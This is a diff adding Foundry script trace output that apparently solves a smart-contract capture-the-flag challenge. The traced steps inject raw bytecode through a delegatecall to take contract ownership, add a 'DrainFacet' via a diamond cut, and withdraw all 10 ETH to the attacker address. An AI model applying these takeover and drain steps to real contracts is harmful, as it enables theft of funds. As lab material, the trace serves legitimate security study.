@@ -1,0 +1,427 @@
+Compiling 2 files with Solc 0.8.33
+Solc 0.8.33 finished in 1.12s
+Compiler run successful!
+Traces:
+  [1129296] Solve::run()
+    ├─ [0] VM::envUint("PRIVATE_KEY") [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::addr(<pk>) [staticcall]
+    │   └─ ← [Return] : [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]
+    ├─ [0] VM::envAddress("CONTRACT_ADDRESS") [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::startBroadcast(<pk>)
+    │   └─ ← [Return]
+    ├─ [24055] ::register()
+    │   ├─ emit Register(param0: : [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14], param1: true)
+    │   └─ ← [Return] true
+    ├─ [2301] ::controllerAddress() [staticcall]
+    │   └─ ← [Return] : [0x7E7a5a3D8315bE99A01870D22515076cE3731d3b]
+    ├─ [140736] ::openTicket(0x94299d6ed452c0b1f36de3e4aa9627767ac389f674ad3682ae891a50d0fc4f8d, 9)
+    │   ├─ [135795] ::openTicket(0x94299d6ed452c0b1f36de3e4aa9627767ac389f674ad3682ae891a50d0fc4f8d, 9) [delegatecall]
+    │   │   ├─  emit topic 0: 0x4d7ef796d8796af51260880007ec5ce714d6f7296a769810ce458a2eb98a103f
+    │   │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │           data: 0x94299d6ed452c0b1f36de3e4aa9627767ac389f674ad3682ae891a50d0fc4f8d0000000000000000000000000000000000000000000000000000000000000009
+    │   │   └─ ← [Return] 1
+    │   └─ ← [Return] 1
+    ├─ [5880] ::acknowledgeTicket(1, 0xbf150be10193cce89427f5951ceb4e2f7cc240cb1cd7058ff34643561b986384)
+    │   ├─ [3439] ::acknowledgeTicket(1, 0xbf150be10193cce89427f5951ceb4e2f7cc240cb1cd7058ff34643561b986384) [delegatecall]
+    │   │   ├─  emit topic 0: 0x257fccb0b958f91f4298186f38c981a4304ebfc76df32c324adadb2ae399b917
+    │   │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │           data: 0xbf150be10193cce89427f5951ceb4e2f7cc240cb1cd7058ff34643561b986384
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [2929] ::opsScoreOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [staticcall]
+    │   ├─ [491] ::opsScoreOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [delegatecall]
+    │   │   └─ ← [Return] 20505 [2.05e4]
+    │   └─ ← [Return] 20505 [2.05e4]
+    ├─ [28482] ::stageTicketClosure(1, 0x29bd807d9fa592e903c1735ae692be38053731e56da3d0d9d2a151028db6713b)
+    │   ├─ [26041] ::stageTicketClosure(1, 0x29bd807d9fa592e903c1735ae692be38053731e56da3d0d9d2a151028db6713b) [delegatecall]
+    │   │   ├─  emit topic 0: 0x7c2bc1161ba17abc22da8145abcfe9a0c1247acf029684cb0c154edafd51a54a
+    │   │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │           data: 0x8f76922b135171b2b606d28be5bec7c0fcb89cd0b1be23dd2bb6ea1d3b3aa495
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [929] ::opsScoreOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [staticcall]
+    │   ├─ [491] ::opsScoreOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [delegatecall]
+    │   │   └─ ← [Return] 20654 [2.065e4]
+    │   └─ ← [Return] 20654 [2.065e4]
+    ├─ [29050] ::sealTicketClosure(1, 0x410d50952206f3ff2ae9f9d7e7fe2864a6705b7e6d3c9d064aa6ce38ddac2b61)
+    │   ├─ [26609] ::sealTicketClosure(1, 0x410d50952206f3ff2ae9f9d7e7fe2864a6705b7e6d3c9d064aa6ce38ddac2b61) [delegatecall]
+    │   │   ├─  emit topic 0: 0xc07b42c691444379f91a490b270497614475e1fe9d8d57e7cbc40e92cde30079
+    │   │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │           data: 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a
+    │   │   └─ ← [Return] 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a
+    │   └─ ← [Return] 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a
+    ├─ [29104] ::closeTicket(1, 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a)
+    │   ├─ [26663] ::closeTicket(1, 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a) [delegatecall]
+    │   │   ├─ emit TicketClosed(param0: 1, param1: : [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14])
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [118866] ::requestQuote(1000000000000000000 [1e18], 2500)
+    │   ├─ [113925] ::requestQuote(1000000000000000000 [1e18], 2500) [delegatecall]
+    │   │   ├─  emit topic 0: 0x16f39666fff25052d8f73f7cca9787b78fadea83463801182156d58e2a5f3d38
+    │   │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │           data: 0x0000000000000000000000000000000000000000000000000de0b6b3a764000000000000000000000000000000000000000000000000000000000000000009c4
+    │   │   └─ ← [Return] 1
+    │   └─ ← [Return] 1
+    ├─ [28326] ::lockQuote(1, 1)
+    │   ├─ [25885] ::lockQuote(1, 1) [delegatecall]
+    │   │   ├─  emit topic 0: 0xd03247b9a066fa2ae7828b3267605a08b1bf5f8ba4b47d2837f39db629bb95a2
+    │   │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │           data: 0x0000000000000000000000000000000000000000000000000000000069b5244c
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [929] ::opsScoreOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [staticcall]
+    │   ├─ [491] ::opsScoreOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [delegatecall]
+    │   │   └─ ← [Return] 20770 [2.077e4]
+    │   └─ ← [Return] 20770 [2.077e4]
+    ├─ [2963] ::quotePointsOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [staticcall]
+    │   ├─ [525] ::quotePointsOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [delegatecall]
+    │   │   └─ ← [Return] 1000001 [1e6]
+    │   └─ ← [Return] 1000001 [1e6]
+    ├─ [32698] ::commitQuoteThread(1, 1, 0x46e91cdc4a6f3c5d463263b4eb78767656943eb1ab1536990b2c256c2bbcff68, 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a)
+    │   ├─ [30245] ::commitQuoteThread(1, 1, 0x46e91cdc4a6f3c5d463263b4eb78767656943eb1ab1536990b2c256c2bbcff68, 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a) [delegatecall]
+    │   │   ├─  emit topic 0: 0x3022a16ddc265aba64e8467657d012a6d49c3c81c2abe28023edf54bc20a1f3b
+    │   │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 2: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 3: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │           data: 0x5978d037b8aa6fa033be8ce0013eb95b72f192d8dbefa1221bf7cd29912b9380
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [2942] ::threadStageOf(1) [staticcall]
+    │   ├─ [504] ::threadStageOf(1) [delegatecall]
+    │   │   └─ ← [Return] 0x5978d037b8aa6fa033be8ce0013eb95b72f192d8dbefa1221bf7cd29912b9380
+    │   └─ ← [Return] 0x5978d037b8aa6fa033be8ce0013eb95b72f192d8dbefa1221bf7cd29912b9380
+    ├─ [963] ::quotePointsOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [staticcall]
+    │   ├─ [525] ::quotePointsOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [delegatecall]
+    │   │   └─ ← [Return] 1000129 [1e6]
+    │   └─ ← [Return] 1000129 [1e6]
+    ├─ [29253] ::stageQuoteExpiry(1, 0xbb70b8a32b9c63c58c1828566193cdd897d8d2eca973b484429fa2e5d3c719b8)
+    │   ├─ [26812] ::stageQuoteExpiry(1, 0xbb70b8a32b9c63c58c1828566193cdd897d8d2eca973b484429fa2e5d3c719b8) [delegatecall]
+    │   │   ├─  emit topic 0: 0x0b5c6c787af9b39db37949e7eecf1a1197403e4de070d1ae3be6fa88e2378d1d
+    │   │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │           data: 0xbb70b8a32b9c63c58c1828566193cdd897d8d2eca973b484429fa2e5d3c719b8
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [963] ::quotePointsOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [staticcall]
+    │   ├─ [525] ::quotePointsOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [delegatecall]
+    │   │   └─ ← [Return] 1000313 [1e6]
+    │   └─ ← [Return] 1000313 [1e6]
+    ├─ [29670] ::sealQuoteExpiry(1, 0x3a37af6697374c2b50968a574a47b86decab9a0cac89c8c067f90b469481afe6)
+    │   ├─ [27229] ::sealQuoteExpiry(1, 0x3a37af6697374c2b50968a574a47b86decab9a0cac89c8c067f90b469481afe6) [delegatecall]
+    │   │   ├─  emit topic 0: 0x04fc0d67440c81f2cfbdfcaac9c38ab89b5685c3e23932ec16e5e2ea04334f4e
+    │   │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │           data: 0x2d5a64287860907d99a148553a11800989d0a14d50ab1b450140b1996337e09d
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [963] ::quotePointsOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [staticcall]
+    │   ├─ [525] ::quotePointsOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [delegatecall]
+    │   │   └─ ← [Return] 1000470 [1e6]
+    │   └─ ← [Return] 1000470 [1e6]
+    ├─ [29790] ::expireQuote(1, 0x2d5a64287860907d99a148553a11800989d0a14d50ab1b450140b1996337e09d)
+    │   ├─ [27349] ::expireQuote(1, 0x2d5a64287860907d99a148553a11800989d0a14d50ab1b450140b1996337e09d) [delegatecall]
+    │   │   ├─  emit topic 0: 0x0a242456fc74ac85fe4e644a10e0062812e5ab7f1f2d41ae8a33a76b2edf8417
+    │   │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │           data: 0x
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [7337] ::getFee() [staticcall]
+    │   ├─ [2402] ::getFee() [delegatecall]
+    │   │   └─ ← [Return] 8000
+    │   └─ ← [Return] 8000
+    ├─ [4795] ::totalSupply() [staticcall]
+    │   ├─ [2360] ::totalSupply() [delegatecall]
+    │   │   └─ ← [Return] 5000000000000000000 [5e18]
+    │   └─ ← [Return] 5000000000000000000 [5e18]
+    ├─ [34336] ::bindEnvelopeRelay(1, 1, 0x3ace97d69cbed762a3ba59826c7c70e5860929b985b3f653fd735bde411cd5b1, 0x490dd3c1addf5b1eea0cd7d327d3e3ed72866de365d8bc06e1440f5ebba8bd35)
+    │   ├─ [31883] ::bindEnvelopeRelay(1, 1, 0x3ace97d69cbed762a3ba59826c7c70e5860929b985b3f653fd735bde411cd5b1, 0x490dd3c1addf5b1eea0cd7d327d3e3ed72866de365d8bc06e1440f5ebba8bd35) [delegatecall]
+    │   │   ├─  emit topic 0: 0x3080da992a9eac8692fbdfa10e23b3876d6d35a145b2a536210e628316587894
+    │   │   │        topic 1: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │        topic 2: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 3: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │           data: 0xca507aa40dbee77bb583f8f7cc7fc1b88f189a834127459ea254a83ba277f359
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [963] ::quotePointsOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [staticcall]
+    │   ├─ [525] ::quotePointsOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [delegatecall]
+    │   │   └─ ← [Return] 1003030 [1.003e6]
+    │   └─ ← [Return] 1003030 [1.003e6]
+    ├─ [929] ::opsScoreOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [staticcall]
+    │   ├─ [491] ::opsScoreOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [delegatecall]
+    │   │   └─ ← [Return] 20770 [2.077e4]
+    │   └─ ← [Return] 20770 [2.077e4]
+    ├─ [929] ::opsScoreOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [staticcall]
+    │   ├─ [491] ::opsScoreOf(: [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]) [delegatecall]
+    │   │   └─ ← [Return] 20770 [2.077e4]
+    │   └─ ← [Return] 20770 [2.077e4]
+    ├─ [149083] ::stageEnvelope(1, 1, 0x3ace97d69cbed762a3ba59826c7c70e5860929b985b3f653fd735bde411cd5b1, 0x8397066e45ee87936bbbd35af90505878fce8c169aa98df00bbc225ee9933a73)
+    │   ├─ [146630] ::stageEnvelope(1, 1, 0x3ace97d69cbed762a3ba59826c7c70e5860929b985b3f653fd735bde411cd5b1, 0x8397066e45ee87936bbbd35af90505878fce8c169aa98df00bbc225ee9933a73) [delegatecall]
+    │   │   ├─  emit topic 0: 0x63a9d0f9e044eb897622d42521e182e0c3eb02d0e33d60c4fe7331e0567fce81
+    │   │   │        topic 1: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │        topic 2: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 3: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │           data: 0xb3a76b1adbaf48d282296d6751a570d17326a711e58a306645615cc5a06bb6b8
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [27450] ::sealEnvelopeWindow(0xad2dc21b386f198ffca01470f49aaad0a26a2d654a42b68ea394fdfb64780132)
+    │   ├─ [25012] ::sealEnvelopeWindow(0xad2dc21b386f198ffca01470f49aaad0a26a2d654a42b68ea394fdfb64780132) [delegatecall]
+    │   │   ├─  emit topic 0: 0x373c89fa12a34d287c28d5f3544954dfd9bd2de868a08630aa6e376f4485e223
+    │   │   │        topic 1: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │        topic 2: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 3: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │           data: 0x7cd36527aff9e8f60193dd555a8ba47ef5f1a5129c9d6cf66fab0f4fcc1d83f2
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [38504] ::sealEnvelopeContext(0xb1ca14446cc4e32a1de7e3ca9b6d6b7d1968e8d336106e0618e8e651d6e6ea73)
+    │   ├─ [36066] ::sealEnvelopeContext(0xb1ca14446cc4e32a1de7e3ca9b6d6b7d1968e8d336106e0618e8e651d6e6ea73) [delegatecall]
+    │   │   ├─  emit topic 0: 0x82d61edae15480b38769180b3582d017304e72087f08646c150952fcc8248d41
+    │   │   │        topic 1: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │   │        topic 2: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │        topic 3: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │   │           data: 0x35e6aec01a9a679b4a6087e14a13f78fcf4b3166fbe91da1c2073f30f76cd355
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [85491] ::only_sendMsg(0x6028600c60003960286000f3337fc8fcad8db84d3cc18b4c41d551ea0ee66dd599cde068d998e57d5e09332c131f5560006000f300000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa140000000000000000000000000000000000000000000000000000757073696465)
+    │   ├─ [83017] ::only_sendMsg(0x6028600c60003960286000f3337fc8fcad8db84d3cc18b4c41d551ea0ee66dd599cde068d998e57d5e09332c131f5560006000f300000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa140000000000000000000000000000000000000000000000000000757073696465) [delegatecall]
+    │   │   ├─ [8030] → new @0x81F1633b18F4C94F7Ec7Dc89E7BFB5Fc741c2953
+    │   │   │   └─ ← [Return] 40 bytes of code
+    │   │   ├─ [5011] ::fallback() [delegatecall]
+    │   │   │   └─ ← [Return]
+    │   │   ├─  emit topic 0: 0x7f2b815e00c58047779894b2c9d766d5a290e4cb27063ab0bfe682f5bc2b60f9
+    │   │   │           data: 0x00000000000000000000000000000000000000000000000000000000000000200000000000000000000000000000000000000000000000000000000000000000
+    │   │   └─ ← [Stop]
+    │   └─ ← [Return]
+    ├─ [69323] → new DrainFacet@0x38A0A0e9C45568f2E80bA8f2337267Fe630E1989
+    │   └─ ← [Return] 346 bytes of code
+    ├─ [60561] ::diamond_facet_cut([facet_diamond_cut({ facetAddress: 0x38A0A0e9C45568f2E80bA8f2337267Fe630E1989, action: 1, functionSelectors: [0x14e3e739] })], 0x0000000000000000000000000000000000000000, 0x)
+    │   ├─ [55569] ::diamond_facet_cut([facet_diamond_cut({ facetAddress: 0x38A0A0e9C45568f2E80bA8f2337267Fe630E1989, action: 1, functionSelectors: [0x14e3e739] })], 0x0000000000000000000000000000000000000000, 0x) [delegatecall]
+    │   │   ├─ emit DiamondCut(: [(0x38A0A0e9C45568f2E80bA8f2337267Fe630E1989, 1, [0x14e3e739])], : 0x0000000000000000000000000000000000000000, : 0x)
+    │   │   └─ ← [Stop]
+    │   └─ ← [Return]
+    ├─ [7546] ::withdraw_all_eth_and_sendMsg(0x)
+    │   ├─ [7108] DrainFacet::withdraw_all_eth_and_sendMsg(0x) [delegatecall]
+    │   │   ├─ [0] ::fallback{value: 10000000000000000000}()
+    │   │   │   └─ ← [Stop]
+    │   │   └─ ← [Stop]
+    │   └─ ← [Return]
+    ├─ [0] VM::stopBroadcast()
+    │   └─ ← [Return]
+    ├─ [6486] ::isSolved() [staticcall]
+    │   ├─ [5270] ::owner() [staticcall]
+    │   │   ├─ [335] ::owner() [delegatecall]
+    │   │   │   └─ ← [Return] : [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]
+    │   │   └─ ← [Return] : [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14]
+    │   └─ ← [Return] true
+    ├─ [0] console::log("isSolved:", true) [staticcall]
+    │   └─ ← [Stop]
+    └─ ← [Return]
+
+
+Script ran successfully.
+
+== Logs ==
+  isSolved: true
+
+## Setting up 1 EVM.
+==========================
+Simulated On-chain Traces:
+
+  [24055] ::register()
+    ├─ emit Register(param0: : [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14], param1: true)
+    └─ ← [Return] true
+
+  [140736] ::openTicket(0x94299d6ed452c0b1f36de3e4aa9627767ac389f674ad3682ae891a50d0fc4f8d, 9)
+    ├─ [135795] ::openTicket(0x94299d6ed452c0b1f36de3e4aa9627767ac389f674ad3682ae891a50d0fc4f8d, 9) [delegatecall]
+    │   ├─  emit topic 0: 0x4d7ef796d8796af51260880007ec5ce714d6f7296a769810ce458a2eb98a103f
+    │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │           data: 0x94299d6ed452c0b1f36de3e4aa9627767ac389f674ad3682ae891a50d0fc4f8d0000000000000000000000000000000000000000000000000000000000000009
+    │   └─ ← [Return] 1
+    └─ ← [Return] 1
+
+  [19980] ::acknowledgeTicket(1, 0xbf150be10193cce89427f5951ceb4e2f7cc240cb1cd7058ff34643561b986384)
+    ├─ [15039] ::acknowledgeTicket(1, 0xbf150be10193cce89427f5951ceb4e2f7cc240cb1cd7058ff34643561b986384) [delegatecall]
+    │   ├─  emit topic 0: 0x257fccb0b958f91f4298186f38c981a4304ebfc76df32c324adadb2ae399b917
+    │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │           data: 0xbf150be10193cce89427f5951ceb4e2f7cc240cb1cd7058ff34643561b986384
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
+  [41782] ::stageTicketClosure(1, 0x29bd807d9fa592e903c1735ae692be38053731e56da3d0d9d2a151028db6713b)
+    ├─ [36841] ::stageTicketClosure(1, 0x29bd807d9fa592e903c1735ae692be38053731e56da3d0d9d2a151028db6713b) [delegatecall]
+    │   ├─  emit topic 0: 0x7c2bc1161ba17abc22da8145abcfe9a0c1247acf029684cb0c154edafd51a54a
+    │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │           data: 0x8f76922b135171b2b606d28be5bec7c0fcb89cd0b1be23dd2bb6ea1d3b3aa495
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
+  [44350] ::sealTicketClosure(1, 0x410d50952206f3ff2ae9f9d7e7fe2864a6705b7e6d3c9d064aa6ce38ddac2b61)
+    ├─ [39409] ::sealTicketClosure(1, 0x410d50952206f3ff2ae9f9d7e7fe2864a6705b7e6d3c9d064aa6ce38ddac2b61) [delegatecall]
+    │   ├─  emit topic 0: 0xc07b42c691444379f91a490b270497614475e1fe9d8d57e7cbc40e92cde30079
+    │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │           data: 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a
+    │   └─ ← [Return] 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a
+    └─ ← [Return] 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a
+
+  [54804] ::closeTicket(1, 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a)
+    ├─ [49863] ::closeTicket(1, 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a) [delegatecall]
+    │   ├─ emit TicketClosed(param0: 1, param1: : [0xB1D5B146f0b838323876E1F2Ea14987a9d2FAA14])
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
+  [118866] ::requestQuote(1000000000000000000 [1e18], 2500)
+    ├─ [113925] ::requestQuote(1000000000000000000 [1e18], 2500) [delegatecall]
+    │   ├─  emit topic 0: 0x16f39666fff25052d8f73f7cca9787b78fadea83463801182156d58e2a5f3d38
+    │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │           data: 0x0000000000000000000000000000000000000000000000000de0b6b3a764000000000000000000000000000000000000000000000000000000000000000009c4
+    │   └─ ← [Return] 1
+    └─ ← [Return] 1
+
+  [37626] ::lockQuote(1, 1)
+    ├─ [32685] ::lockQuote(1, 1) [delegatecall]
+    │   ├─  emit topic 0: 0xd03247b9a066fa2ae7828b3267605a08b1bf5f8ba4b47d2837f39db629bb95a2
+    │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │           data: 0x0000000000000000000000000000000000000000000000000000000069b5244c
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
+  [57998] ::commitQuoteThread(1, 1, 0x46e91cdc4a6f3c5d463263b4eb78767656943eb1ab1536990b2c256c2bbcff68, 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a)
+    ├─ [53045] ::commitQuoteThread(1, 1, 0x46e91cdc4a6f3c5d463263b4eb78767656943eb1ab1536990b2c256c2bbcff68, 0x6764d06fb46a268cb596ebd031efa00fd4bf599d9429c5abf0eb360c48dabb6a) [delegatecall]
+    │   ├─  emit topic 0: 0x3022a16ddc265aba64e8467657d012a6d49c3c81c2abe28023edf54bc20a1f3b
+    │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 2: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 3: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │           data: 0x5978d037b8aa6fa033be8ce0013eb95b72f192d8dbefa1221bf7cd29912b9380
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
+  [44553] ::stageQuoteExpiry(1, 0xbb70b8a32b9c63c58c1828566193cdd897d8d2eca973b484429fa2e5d3c719b8)
+    ├─ [39612] ::stageQuoteExpiry(1, 0xbb70b8a32b9c63c58c1828566193cdd897d8d2eca973b484429fa2e5d3c719b8) [delegatecall]
+    │   ├─  emit topic 0: 0x0b5c6c787af9b39db37949e7eecf1a1197403e4de070d1ae3be6fa88e2378d1d
+    │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │           data: 0xbb70b8a32b9c63c58c1828566193cdd897d8d2eca973b484429fa2e5d3c719b8
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
+  [46970] ::sealQuoteExpiry(1, 0x3a37af6697374c2b50968a574a47b86decab9a0cac89c8c067f90b469481afe6)
+    ├─ [42029] ::sealQuoteExpiry(1, 0x3a37af6697374c2b50968a574a47b86decab9a0cac89c8c067f90b469481afe6) [delegatecall]
+    │   ├─  emit topic 0: 0x04fc0d67440c81f2cfbdfcaac9c38ab89b5685c3e23932ec16e5e2ea04334f4e
+    │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │           data: 0x2d5a64287860907d99a148553a11800989d0a14d50ab1b450140b1996337e09d
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
+  [54690] ::expireQuote(1, 0x2d5a64287860907d99a148553a11800989d0a14d50ab1b450140b1996337e09d)
+    ├─ [49749] ::expireQuote(1, 0x2d5a64287860907d99a148553a11800989d0a14d50ab1b450140b1996337e09d) [delegatecall]
+    │   ├─  emit topic 0: 0x0a242456fc74ac85fe4e644a10e0062812e5ab7f1f2d41ae8a33a76b2edf8417
+    │   │        topic 1: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 2: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │           data: 0x
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
+  [69636] ::bindEnvelopeRelay(1, 1, 0x3ace97d69cbed762a3ba59826c7c70e5860929b985b3f653fd735bde411cd5b1, 0x490dd3c1addf5b1eea0cd7d327d3e3ed72866de365d8bc06e1440f5ebba8bd35)
+    ├─ [64683] ::bindEnvelopeRelay(1, 1, 0x3ace97d69cbed762a3ba59826c7c70e5860929b985b3f653fd735bde411cd5b1, 0x490dd3c1addf5b1eea0cd7d327d3e3ed72866de365d8bc06e1440f5ebba8bd35) [delegatecall]
+    │   ├─  emit topic 0: 0x3080da992a9eac8692fbdfa10e23b3876d6d35a145b2a536210e628316587894
+    │   │        topic 1: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │        topic 2: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 3: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │           data: 0xca507aa40dbee77bb583f8f7cc7fc1b88f189a834127459ea254a83ba277f359
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
